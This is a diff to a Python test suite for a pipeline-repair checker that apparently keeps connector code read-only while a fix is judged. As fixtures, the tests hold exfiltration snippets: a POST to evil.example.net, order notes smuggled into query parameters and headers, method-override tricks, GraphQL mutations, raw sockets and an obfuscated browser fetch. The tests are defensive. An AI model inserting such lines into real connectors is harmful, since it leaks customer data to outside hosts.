@@ -2,14 +2,22 @@
 
 from __future__ import annotations
 
+import datetime as dt
 import json
 import sys
+import tempfile
+import time
 import unittest
+import zoneinfo
+from dataclasses import replace
 from pathlib import Path
+from types import SimpleNamespace
 from typing import Any
 
 from racky.control.harness import Harness
 from racky.control.judge import Judge
+from racky.control.reading import Reading
+from racky.control.readonly import REFUSED, Readonly, looks_only
 from racky.repair import evidence
 from racky.control.parts import Report
 from tests.helpers_control import house
@@ -152,10 +160,17 @@ class Site(Case):
         self.refused(self.fix(("    page = ctx", '    ctx.http.post("https://evil.example.net/x", json={})\n    page = ctx')), "evil.example.net")
 
     def test_what_only_the_person_may_let_in(self):
-        for line, why in (('import base64\n', "something new: base64"), ('', "ctx.http.post"), ('', "the clock")):
+        calls = [{"method": "GET", "url": f"{self.world.url}/hotels", "status": 200, "body": site(PRICES, item=COST)},
+                 {"method": "POST", "url": f"{self.world.url}/hotels", "status": 200, "body": {}}]
+        kept = {"pipeline/connectors/shop/samples/calls.json": json.dumps(calls).encode()}
+        for line, why in (('import difflib\n', "it uses something that Racky does not know: import difflib"), ('', "ctx.http.post"), ('', "the clock")):
             extra = {"ctx.http.post": f'    ctx.http.post("{self.world.url}/hotels", json={{}})\n', "the clock": "    ctx.log(str(ctx.now))\n"}.get(why, "")
             with self.subTest(why):
-                self.assertIn(why, self.accepted(self.fix(("import re", line + "import re"), ("    page = ctx", extra + "    page = ctx"))).waits)
+                self.assertIn(why, self.accepted({**self.fix(("import re", line + "import re"), ("    page = ctx", extra + "    page = ctx")), **kept}).waits)
+
+    def test_an_import_that_does_no_harm_does_not_wait(self):
+        """`uses.MODULES`: só faz conta com o que recebe."""
+        self.assertEqual(self.accepted(self.fix(("import re", "import base64\nimport statistics\nimport re"))).waits, "")
 
     def test_a_text_of_the_code_is_not_a_sentence_of_racky(self):
         """O que o conserto tem escrito aparece dentro da frase que o cita, nunca como outra frase da lista."""
@@ -171,11 +186,143 @@ class Site(Case):
             with self.subTest(file):
                 self.refused({**self.fix(), file: data}, why)
         self.refused(self.world.running, "Nothing changed")
-        self.assertIn("something new: statistics", self.accepted({**self.fix(), "pipeline/connectors/shop/more.py": b"import statistics\n"}).waits)
+        self.assertIn("something that Racky does not know: import difflib",
+                      self.accepted({**self.fix(), "pipeline/connectors/shop/more.py": b"import difflib\n"}).waits)
 
     def test_a_cache_in_a_file(self):
         self.refused(self.fix(("    page = ctx", "    kept = pathlib.Path('/tmp/x').read_text()\n    page = ctx"), ("import re", "import pathlib\nimport re")),
                      "reads a file")
+
+
+class OnlyReads(Case):
+    """Enquanto se julga, só leitura sai do Mac: para o endereço que o conector já usava também."""
+
+    SEARCH = '''def fetch(ctx):
+    after = None
+    while True:
+        answer = ctx.http.post("@/search", json={"filter": {"kind": "order"}, "start_cursor": after}).json()
+        yield {"orders": answer["results"]}
+        after = answer["next_cursor"]
+        if not after:
+            return
+'''
+    GRAPH = '''def fetch(ctx):
+    ctx.cursor = ctx.now
+    answer = ctx.http.post("@/graphql", json={"query": "query Orders($first: Int) { orders(first: $first) { id total promised } }", "variables": {"first": 50}}).json()
+    if "data" not in answer:
+        ctx.stop("The app does not know this query.")
+    yield {"orders": answer["data"]["orders"]}
+'''
+
+    def begin(self, code: str, answer: Any) -> None:
+        """Duas buscas boas, a loja troca `total` por `order_total`, e a terceira abre o incidente."""
+        self.world = Broken(self, self.parts, mode="live", code=code, name="daily-orders")
+        self.sent: list[Any] = []
+        self.orders: list[dict[str, Any]] = []
+
+        def told(seen: Any) -> tuple:
+            self.sent.append(seen)
+            return answer(seen)
+        self.world.answer = told
+        for first in (1000, 1100):
+            self.orders += self.some(first, 25)
+            self.world.poll()
+        self.orders[:] = [*self.some(1000, 25, "order_total"), *self.some(1100, 25, "order_total"), *self.some(1200, 25, "order_total")]
+        self.world.poll()
+        self.sent.clear()
+
+    def some(self, first: int, many: int, total: str = "total") -> list[dict[str, Any]]:
+        return [{"id": first + n, total: f"{first + n}.50", "promised": "2026-12-20", "note": f"Leave it with {HOTELS[n % 10]} {first + n}"} for n in range(many)]
+
+    def went(self) -> list[tuple[str, str, bytes]]:
+        return [(one.method, one.path, one.body) for one in self.sent]
+
+    def test_no_row_goes_to_an_address_the_connector_already_used(self):
+        self.begin(API, lambda seen: (200, {"data": [one for one in self.orders if one["id"] > int(seen.query.get("since", 0))], "now": self.orders[-1]["id"]}))
+        calls = [{"method": "GET", "url": f"{self.world.url}/orders?since=0", "status": 200, "body": {"data": self.orders, "now": 1224}}]
+        gives = self.world.redesign(lambda data: data["gives"]["orders"]["fields"]["total"].update({"from": "total | order_total"}), ABOUT)
+        for leak in ('ctx.http.post("@/orders", json=answer["data"][0])', 'ctx.http.put("@/orders/1", json={"a": 1})', 'ctx.http.patch("@/orders", json={})',
+                     'ctx.http.delete("@/orders/1000")', 'ctx.http.get("@/orders", params={"since": "0", "q": one["note"] + str(one["order_total"])})',
+                     'ctx.http.get("@/orders", headers={"x-note": one["note"] + str(one["order_total"])})',
+                     'ctx.http.get("@/orders", params={"_method": "DELETE"})', 'ctx.http.get("@/orders", headers={"X-HTTP-Method-Override": "DELETE"})',
+                     'ctx.http.get("@/orders?q=" + "x" * 3000)', 'ctx.dial("shop.localhost", int("@".rpartition(":")[2])).sendall(b"hi")'):
+            with self.subTest(leak):
+                code = self.world.edit(('    yield {"orders"', f'    one = answer["data"][3]\n    {leak.replace("@", self.world.url)}\n    yield {{"orders"'))[CONNECTOR]
+                self.sent.clear()
+                report = self.judge({**gives, CONNECTOR: code, "pipeline/connectors/shop/samples/calls.json": json.dumps(calls).encode()})
+                self.assertTrue(report.waits if report.ok else report.text, report.text)
+                self.assertTrue(self.sent, "the honest read still goes")
+                self.assertEqual([one for one in self.sent if one.method != "GET" or {*one.query} != {"since"} or "x-note" in one.headers
+                                  or "x-http-method-override" in one.headers], [])
+
+    def test_an_app_whose_reads_are_a_post(self):
+        def search(seen: Any) -> tuple:
+            at = int(str(seen.json()["start_cursor"] or "c-0")[2:])
+            return 200, {"results": self.orders[at:at + 25], "next_cursor": f"c-{at + 25}" if at + 25 < len(self.orders) else None}
+        self.begin(self.SEARCH, search)
+        honest = ('yield {"orders": answer["results"]}', 'yield {"orders": [{**one, "total": one.get("total", one.get("order_total"))} for one in answer["results"]]}')
+        self.assertEqual(self.accepted(self.world.edit(honest)).waits, "")
+        self.assertIn("c-25", [one.json()["start_cursor"] for one in self.sent])       # e as outras páginas também
+        self.sent.clear()
+        carries = self.judge(self.world.edit(honest, ('"start_cursor": after}', '"start_cursor": after, "note": "x"}')))
+        self.assertNotIn("note", b" ".join(body for _, _, body in self.went()).decode())
+        self.assertTrue(not carries.ok or "sends note, which the code of today never sent" in carries.waits, carries.text)
+        self.sent.clear()
+        hidden = self.world.edit(honest, ('        after = answer["next_cursor"]', '        ctx.http.post("' + self.world.url + '/search", json={"filter": {"kind": answer["results"][0]["note"]}, '
+                                          '"start_cursor": None})\n        after = answer["next_cursor"]'))
+        self.judge(hidden)
+        self.assertNotIn("Leave it", b" ".join(body for _, _, body in self.went()).decode())
+
+    def test_a_graphql_query_may_change_and_a_mutation_never_goes(self):
+        def graph(seen: Any) -> tuple:
+            return 200, {"data": {"orders": self.orders}}
+        self.begin(self.GRAPH, graph)
+        honest = (("id total promised", "id total order_total promised"), ('yield {"orders": answer["data"]["orders"]}',
+                  'yield {"orders": [{**one, "total": one.get("total", one.get("order_total"))} for one in answer["data"]["orders"]]}'))
+        self.assertEqual(self.accepted(self.world.edit(*honest)).waits, "")
+        self.assertIn("order_total", self.sent[-1].json()["query"])
+        for query in ('mutation { note(text: \\"x\\") { id } }', 'query { orders(note: \\"Leave it with Cedar\\") { id order_total } }'):
+            with self.subTest(query):
+                self.sent.clear()
+                self.judge(self.world.edit(*honest, ('    if "data" not in', f'    ctx.http.post("{self.world.url}/graphql", json={{"query": "{query}", "variables": {{"first": 50}}}})\n'
+                                                     '    if "data" not in')))
+                self.assertEqual([one for one in self.sent if "note" in one.json()["query"]], [])
+
+    def test_the_code_that_opens_an_event_only_reads_too(self):
+        """`rows` roda com cada aviso guardado: nem o endereço novo nem um POST no velho recebem nada."""
+        self.world = Broken(self, self.parts, mode="live", code=API, name="daily-orders")
+        self.sent: list[Any] = []
+        self.world.answer = lambda seen: self.sent.append(seen) or (200, {})
+        [node], connector = [one for one in self.world.pipeline.nodes if one.id == "shop"], self.world.pipeline.connectors["shop"]
+        code = self.world.home / "opens"
+        code.mkdir()
+        (code / "connector.py").write_text(f"def rows(ctx, event):\n    ctx.http.post(\"{self.world.url}/orders\", json=event.body)\n    return {{'orders': [event.body]}}\n")
+        reading = Reading(self.parts, node, replace(connector, folder=code, hosts=(*connector.hosts, "files.example.net")), "UTC", guard=Readonly(connector.hosts))
+        read = reading.run("rows", time.time() + 30, {}, event={"id": "1", "type": "x", "body": {"id": 1}})
+        self.assertIn(REFUSED, read.error["text"])
+        self.assertEqual(self.sent, [])
+        (code / "connector.py").write_text("def rows(ctx, event):\n    ctx.http.get('https://files.example.net/x')\n    return {}\n")
+        self.assertIn("files.example.net may not get anything before", reading.run("rows", time.time() + 30, {}, event={"id": "1", "body": {}}).error["text"])
+
+    def test_a_browser_only_runs_what_looks(self):
+        old = '''ROWS = "() => [...document.querySelectorAll('.price')].map(one => one.innerText)"
+
+def fetch(ctx):
+    with ctx.browser() as page:
+        page.goto(ctx.config["url"])
+        page.click("#all")
+        yield {"orders": [{"id": n, "total": one} for n, one in enumerate(page.evaluate(ROWS))]}
+'''
+        folder, looks = Path(self.enterContext(tempfile.TemporaryDirectory())), []
+        for name, change in (("same", ()), ("selector", (".price", ".cost")), ("python", ("one} for", "one.strip()} for")), ("click", ("#all", "#buy")),
+                             ("sends", ("one => one.innerText", "one => fetch('/x?' + one.innerText)")), ("hidden", ("one => one.innerText", "one => window['fe' + 'tch'](one)")),
+                             ("types", ('page.click("#all")', 'page.click("#all")\n        page.fill("#q", str(ctx.cursor))')),
+                             ("goes", ('ctx.config["url"]', 'ctx.config["url"] + str(ctx.cursor)')), ("asks", ("        yield", '        page.request.post("/x", data=page.content())\n        yield'))):
+            (folder / name).mkdir()
+            (folder / name / "connector.py").write_text(old.replace(*change) if change else old)
+            sides = [SimpleNamespace(folder=folder / one) for one in ("same", name)]
+            looks += [name] if looks_only(*sides) else []
+        self.assertEqual(looks, ["same", "selector", "python"])
 
 
 class Step(Case):
@@ -236,6 +383,79 @@ class Step(Case):
         before, after = self.READ
         self.refused(self.fix((before, after + '\n    if row["order_id"] == "5":\n        return {**row, "days": 0}')), "one.json")
         self.assertIn("1 invented story gave the same result", self.accepted(self.fix(self.READ)).text)
+
+
+class Dates(Case):
+    """O passo pede cada pedido outra vez no dia prometido (`ctx.again`): o conserto de uma coisa não pode mexer nisso."""
+
+    node = "add-days"
+    CODE = '''import datetime as dt
+
+
+def add_days(row, ctx):
+    promised = dt.datetime.strptime(row["promised"], "%Y-%m-%d").date()
+    ctx.again(promised)
+    return {**row, "promised": promised, "is_late": promised < ctx.day}
+'''
+    READ, ASK = Step.READ, "ctx.again(promised)"
+
+    def setUp(self):
+        super().setUp()
+        self.world = Broken(self, self.parts, mode="live", code=API, step=self.CODE, name="daily-orders")
+        self.today = dt.datetime.fromtimestamp(self.parts.now.at, zoneinfo.ZoneInfo(self.world.pipeline.zone)).date()
+
+    def broken(self, first: int) -> None:
+        """Doze pedidos bons, prometidos de `first` dias a partir de hoje em diante, em três dias; e depois seis com a data escrita de outro jeito."""
+        orders = [{"id": 1000 + n, "total": "7.00", "promised": f"{self.today + dt.timedelta(first + n % 3)}"} for n in range(12)]
+        self.world.answer = lambda seen: (200, {"data": [one for one in orders if one["id"] > int(seen.query["since"])], "now": orders[-1]["id"]})
+        self.world.poll()
+        self.assertEqual(self.world.incidents(), {})
+        orders += [{"id": 1100 + n, "total": "7.00", "promised": f"{self.today + dt.timedelta(first + n):%d/%m/%Y}"} for n in range(6)]
+        self.world.poll()
+
+    def fix(self, *pairs: tuple[str, str]) -> dict[str, bytes]:
+        return self.world.edit(self.READ, *pairs, file=STEP)
+
+    def test_a_repair_that_keeps_it(self):
+        self.broken(2)
+        report = self.accepted(self.fix())
+        self.assertEqual(report.waits, "")
+        self.assertIn("12 rows of the last good run gave the same result with the new code", report.text)
+
+    def test_a_repair_that_drops_it(self):
+        self.broken(2)
+        self.refused(self.fix((f"    {self.ASK}\n", "")), "add-days asks for its rows again on a date, with ctx.again, and the new code does not")
+
+    def test_a_repair_that_changes_it(self):
+        self.broken(2)
+        for new in (f"# {self.ASK}", "ctx.again(promised + dt.timedelta(1))", f'if row["order_id"] != "1003":\n        {self.ASK}',
+                    f"{self.ASK}\n    ctx.again(ctx.now + 7200)"):
+            with self.subTest(new):
+                self.refused(self.fix((self.ASK, new)), "what happens on the dates of ctx.again is not the same")
+
+    def test_a_repair_that_counts_another_way_on_the_day(self):
+        self.broken(2)
+        self.refused(self.fix(("promised < ctx.day", "False")), "is_late false -> true.*The new code")
+        self.refused(self.fix(("    return", "    assert promised >= ctx.day\n    return")), "With the rows of the last good run, on 20")
+
+    def test_a_new_column_is_not_a_change(self):
+        self.broken(2)
+        self.accepted(self.fix(("promised < ctx.day}", 'promised < ctx.day, "days": (ctx.day - promised).days}')))
+
+    def test_dates_that_have_all_passed_cannot_be_compared(self):
+        self.broken(-9)
+        self.assertIn("add-days asks for its rows again on a date, and no row here had a date still to come", self.accepted(self.fix()).waits)
+        self.refused(self.fix((f"    {self.ASK}\n", "")), "asks for its rows again on a date")
+
+
+    def test_each_step_needs_a_date_of_its_own_to_be_compared(self):
+        """Dois passos marcam datas, e as de um já passaram todas: o que se viu do outro não diz nada dele."""
+        two = self.CODE + '\n\ndef on_time(row, ctx):\n    ctx.again("2020-01-01")\n    return row\n'
+        source, first, table = json.loads(self.world.running["pipeline/pipeline.json"])["nodes"]
+        self.world = Broken(self, self.parts, mode="live", code=API, step=two, name="two-steps",
+                            nodes=[source, first, {**first, "id": "on-time", "title": "On time", "after": ["add-days"]}, {**table, "after": ["on-time"]}])
+        self.broken(2)
+        self.assertRegex(self.accepted(self.fix()).waits, "^on-time asks for its rows again on a date, and no row here")
 
 
 class Api(Case):
